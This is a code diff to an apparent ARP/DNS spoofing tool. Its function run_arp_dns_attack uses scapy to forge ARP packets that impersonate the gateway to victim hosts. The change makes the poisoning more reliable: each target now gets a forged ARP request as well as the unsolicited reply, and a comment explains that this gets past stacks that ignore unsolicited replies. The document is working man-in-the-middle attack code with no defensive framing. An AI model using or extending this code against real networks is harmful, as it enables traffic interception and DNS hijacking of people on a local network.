@@ -174,7 +174,7 @@ def run_arp_dns_attack(
     gateway_mac = resolve_mac(params.iface, params.gateway_ip)
 
     target_macs: dict[str, str] = {}
-    poisons: dict[str, object] = {}
+    poisons: dict[str, list[object]] = {}
     skipped: list[str] = []
     for target_ip, target_mac in params.targets:
         try:
@@ -196,13 +196,27 @@ def run_arp_dns_attack(
             flush=True,
         )
     for ip, mac in target_macs.items():
-        poisons[ip] = scapy["Ether"](src=attacker_mac, dst=mac) / scapy["ARP"](
-            op=2,
-            psrc=params.gateway_ip,
-            pdst=ip,
-            hwdst=mac,
-            hwsrc=attacker_mac,
-        )
+        # Send both an unsolicited reply and a forged request: some stacks
+        # ignore unsolicited replies for an existing entry but still update the
+        # sender mapping on an ARP request.
+        poisons[ip] = [
+            scapy["Ether"](src=attacker_mac, dst=mac)
+            / scapy["ARP"](
+                op=2,
+                psrc=params.gateway_ip,
+                pdst=ip,
+                hwdst=mac,
+                hwsrc=attacker_mac,
+            ),
+            scapy["Ether"](src=attacker_mac, dst=mac)
+            / scapy["ARP"](
+                op=1,
+                psrc=params.gateway_ip,
+                pdst=ip,
+                hwdst=mac,
+                hwsrc=attacker_mac,
+            ),
+        ]
     domain = params.domain.rstrip(".").lower()
     target_ips = set(target_macs)
 
@@ -307,8 +321,9 @@ def run_arp_dns_attack(
         while not stop_event.is_set():
             now = time.monotonic()
             if now - last_send >= params.arp_interval_s:
-                for poison in list(poisons.values()):
-                    scapy["sendp"](poison, iface=params.iface, verbose=False)
+                for packets in list(poisons.values()):
+                    for poison in packets:
+                        scapy["sendp"](poison, iface=params.iface, verbose=False)
                 last_send = now
                 heartbeat()
             if now - last_mac_check >= params.mac_recheck_interval_s:
